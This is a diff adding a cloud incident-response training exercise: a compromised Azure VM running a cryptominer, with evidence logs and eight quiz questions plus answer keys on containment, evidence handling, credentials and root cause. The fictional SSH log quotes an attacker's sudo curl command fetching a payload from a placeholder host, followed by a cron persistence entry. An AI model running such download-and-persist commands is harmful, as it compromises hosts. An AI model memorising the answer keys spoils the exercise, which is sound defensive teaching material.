@@ -14988,4 +14988,185 @@ export const scenarioProjects: ScenarioProject[] = [
       },
     ],
   },
+  {
+    path: "cloud-administration",
+    module: "cloud-incident-response",
+    slug: "respond-to-a-compromised-vm",
+    ticket: {
+      id: "INC-3057",
+      title: "Respond to a Compromised VM",
+      priority: "Critical",
+      from: "Nina Haas, Security Analyst",
+      request:
+        "Defender for Cloud has raised a cryptomining alert on a production VM. I need you to contain it without destroying evidence, deal with any exposed credentials, work out how the attacker got in and help me write the incident report. What do we do, and in what order?",
+      requirements: [
+        "Use the evidence on this page: the alert, the Activity log, the copy of the SSH log and the VM facts.",
+        "Complete all eight parts. A part counts only when your answer is correct; you can try again as often as you like.",
+      ],
+    },
+    evidence: [
+      {
+        id: "alert",
+        title: "Defender for Cloud alert",
+        kind: "log",
+        body:
+          "Severity: High\nAlert: Suspicious process executed (possible cryptocurrency miner)\nResource: vm-web-01 (rg-prod, UK South)\nDetected: 2027-01-14 09:14 UTC\nDetail: process \"kworker-x\" using 98% CPU since 2027-01-12; outbound connections to a mining pool on port 3333\nStatus: New",
+      },
+      {
+        id: "vm",
+        title: "What we know about vm-web-01",
+        kind: "table",
+        body:
+          "Item | Value\nPurpose | Public web server for the retail site\nNetwork interface | vm-web-01-nic in vnet-prod, private address 10.20.1.4\nNSG on the subnet | nsg-web\nIdentity | System-assigned managed identity with Reader on rg-prod and Key Vault Secrets User on kv-prod\nDisks | One managed OS disk, one managed data disk\nActivity log retention | 90 days (default)",
+      },
+      {
+        id: "activity",
+        title: "Activity log for rg-prod (last 10 days)",
+        kind: "log",
+        body:
+          "$ az monitor activity-log list --resource-group rg-prod --offset 10d --query \"[].{time:eventTimestamp, who:caller, op:operationName.value}\" -o table\n\nTime (UTC)            Who                    Operation\n--------------------  ---------------------  ----------------------------------------------------\n2027-01-04 16:20:41   alex@example.com       Microsoft.Network/networkSecurityGroups/securityRules/write\n2027-01-04 16:21:03   alex@example.com       Microsoft.Network/networkSecurityGroups/write\n2027-01-08 11:02:10   priya@example.com      Microsoft.Compute/virtualMachines/extensions/write\n\nThe 2027-01-04 rule was named allow-ssh-any: Allow, Inbound, TCP 22, source *, on nsg-web. Alex's ticket said \"temporary, for a vendor\". It was never removed.",
+      },
+      {
+        id: "authlog",
+        title: "SSH log read from a snapshot copy",
+        kind: "log",
+        body:
+          "(read on an isolated analysis VM from a disk made from the snapshot)\n\n2027-01-11 23:58:02 sshd: Failed password for admin from 198.51.100.77 port 50112\n2027-01-11 23:58:04 sshd: Failed password for admin from 198.51.100.77 port 50118\n... (1,840 more failures, same source address) ...\n2027-01-12 02:14:19 sshd: Accepted password for azureuser from 198.51.100.77 port 52204\n2027-01-12 02:15:40 sudo: azureuser : COMMAND=/usr/bin/curl -o /tmp/kworker-x http://203.0.113.50/x\n2027-01-12 02:16:02 cron: (azureuser) added a crontab entry that starts /tmp/kworker-x every reboot",
+      },
+    ],
+    parts: [
+      {
+        id: "contain",
+        kind: "single",
+        lesson: 3,
+        prompt: "The miner is still running. Which first containment action fits the lessons best?",
+        options: [
+          { id: "a", label: "Attach a deny-all quarantine NSG to the VM's network interface, leaving the VM running." },
+          { id: "b", label: "Delete the VM and its disks so the miner stops for good." },
+          { id: "c", label: "Restart the VM so the miner process is cleared." },
+          { id: "d", label: "Log in to the VM and delete the kworker-x file." },
+        ],
+        answer: "a",
+        explanation:
+          "Lesson 3: prefer isolation over deletion and restricting over shutting down. A deny-all quarantine NSG on the network interface cuts the attacker and the mining pool off while keeping memory, processes and the disk intact for investigation. Deleting or restarting destroys evidence, and logging in to clean up changes timestamps and hides the cause.",
+      },
+      {
+        id: "order",
+        kind: "order",
+        lesson: 1,
+        prompt: "Put the response in a sensible order for the first day.",
+        items: [
+          { id: "review", label: "Hold a blameless post-incident review and write the report with owners and due dates" },
+          { id: "rebuild", label: "Rebuild the VM from a known-good image or template" },
+          { id: "creds", label: "Revoke sessions and rotate the credentials the VM could reach" },
+          { id: "triage", label: "Triage the alert and start the timeline with a named incident lead" },
+          { id: "snapshot", label: "Snapshot the disks and export the logs into locked-down storage" },
+          { id: "isolate", label: "Isolate the VM with the quarantine NSG" },
+        ],
+        answer: ["triage", "isolate", "snapshot", "creds", "rebuild", "review"],
+        explanation:
+          "Lessons 1 to 5: detect and triage first, then contain, preserve evidence before anything changes the disks, deal with the credentials, eradicate and recover by rebuilding rather than cleaning, and finish with the blameless review. Keep the timeline from the first minute.",
+      },
+      {
+        id: "evidence",
+        kind: "multi",
+        lesson: 4,
+        prompt: "Which actions preserve evidence properly? Choose all that apply.",
+        options: [
+          { id: "snap", label: "Snapshot the OS and data disks, tagged with the incident number" },
+          { id: "store", label: "Copy snapshots and exported logs to a separate, locked-down subscription with immutable storage" },
+          { id: "hash", label: "Record a SHA-256 hash and who collected each file, and when" },
+          { id: "copy", label: "Analyse a disk made from the snapshot on a clean, isolated VM" },
+          { id: "browse", label: "Log in to vm-web-01 and browse around to see what changed" },
+          { id: "rebuildfirst", label: "Rebuild the VM first, then take the snapshots" },
+        ],
+        answer: ["snap", "store", "hash", "copy"],
+        explanation:
+          "Lesson 4: snapshot before changing anything, store copies where the compromised identity cannot reach them, keep a chain of custody with hashes, and work on copies. Browsing the original changes timestamps and may run attacker tools, and rebuilding first destroys what you wanted to keep.",
+      },
+      {
+        id: "logs",
+        kind: "table",
+        lesson: 6,
+        prompt: "Nina wants answers from the logs. Match each question to the table or source that holds the answer.",
+        columns: ["Where to look"],
+        rows: [
+          { id: "q1", label: "Who changed the NSG rule on 2027-01-04?", cells: [{ id: "q1", column: "Where to look" }] },
+          { id: "q2", label: "Which Entra accounts signed in from an unfamiliar IP address?", cells: [{ id: "q2", column: "Where to look" }] },
+          { id: "q3", label: "Was a new credential added to an app registration or a role assigned in Entra ID?", cells: [{ id: "q3", column: "Where to look" }] },
+        ],
+        options: [
+          { id: "activity", label: "AzureActivity (subscription activity log)" },
+          { id: "signin", label: "SigninLogs" },
+          { id: "audit", label: "AuditLogs" },
+          { id: "disk", label: "A snapshot of the data disk" },
+        ],
+        answer: { q1: "activity", q2: "signin", q3: "audit" },
+        explanation:
+          "Lesson 6: AzureActivity is the control-plane record of who changed Azure resources, SigninLogs holds Entra sign-ins, and AuditLogs holds changes inside Entra ID such as credentials, roles and consent. Remember that non-interactive and service principal sign-ins sit in other tables.",
+      },
+      {
+        id: "entry",
+        kind: "single",
+        lesson: 5,
+        prompt: "What is the most likely root cause, going by the Activity log and the SSH log?",
+        options: [
+          { id: "a", label: "An NSG rule left open to SSH from any address, and a password that was guessed after thousands of attempts." },
+          { id: "b", label: "A phished administrator account in Microsoft Entra ID." },
+          { id: "c", label: "A vulnerability in the Azure platform itself." },
+          { id: "d", label: "The managed identity's secret was leaked in a Git repository." },
+        ],
+        answer: "a",
+        explanation:
+          "Lesson 5: the root cause is how they got in and why that was possible. allow-ssh-any (TCP 22 from *) was added on 2027-01-04 and never removed, and the SSH log shows over a thousand failed passwords from one address followed by a success. A managed identity has no secret to leak, and nothing shows a platform fault or a phish.",
+      },
+      {
+        id: "identity",
+        kind: "multi",
+        lesson: 7,
+        prompt: "The VM's managed identity can read secrets in kv-prod. Which actions deal with the identity side of the incident? Choose all that apply.",
+        options: [
+          { id: "rotate", label: "Rotate the secrets in kv-prod that the identity could read, and the passwords or keys held in them" },
+          { id: "roles", label: "Review and remove role assignments the VM's identity does not need" },
+          { id: "revoke", label: "Revoke sign-in sessions and check for added MFA methods for any user the attacker could have used" },
+          { id: "persist", label: "Look for persistence: new users, keys, role assignments and the cron entry" },
+          { id: "passwordonly", label: "Reset only the administrator password and close the alert" },
+          { id: "deletekey", label: "Delete a leaked AWS access key straight away so it vanishes from the logs" },
+        ],
+        answer: ["rotate", "roles", "revoke", "persist"],
+        explanation:
+          "Lessons 3 and 7: assume everything the VM's identity could read is exposed and rotate it, remove unneeded roles, revoke sessions and check MFA methods, and hunt for persistence. A password reset alone leaves tokens, keys and sessions alive, and deactivating an access key is better than deleting it because its ID stays visible in the logs.",
+      },
+      {
+        id: "dwell",
+        kind: "single",
+        lesson: 5,
+        prompt: "Using the alert and the SSH log, what is the dwell time between the first successful malicious login and the detection?",
+        options: [
+          { id: "a", label: "About 2 days 7 hours (2027-01-12 02:14 to 2027-01-14 09:14 UTC)" },
+          { id: "b", label: "About 7 hours (the same day)" },
+          { id: "c", label: "About 3 days 10 hours (from the first failed password)" },
+          { id: "d", label: "About 10 days (the Activity log window)" },
+        ],
+        answer: "a",
+        explanation:
+          "Lesson 5: dwell time is the gap between the first malicious activity and its detection. The attacker got in at 02:14 UTC on 12 January and the alert came at 09:14 UTC on 14 January, which is 2 days and 7 hours. A good review asks why 1,840 failed logins raised no alert.",
+      },
+      {
+        id: "action",
+        kind: "single",
+        lesson: 5,
+        prompt: "Which action item belongs in the report?",
+        options: [
+          { id: "a", label: "Remove allow-ssh-any, turn off password logins, and alert on repeated failures. Owner: Priya Raman. Due: 2027-01-21." },
+          { id: "b", label: "Everyone should be more careful with firewall rules." },
+          { id: "c", label: "Alex is to be disciplined for opening port 22." },
+          { id: "d", label: "Improve security." },
+        ],
+        answer: "a",
+        explanation:
+          "Lesson 5: a blameless review fixes systems and processes, and every action has an owner and a due date. Blaming a person makes people hide the next problem, and vague advice with no owner changes nothing.",
+      },
+    ],
+  },
 ];
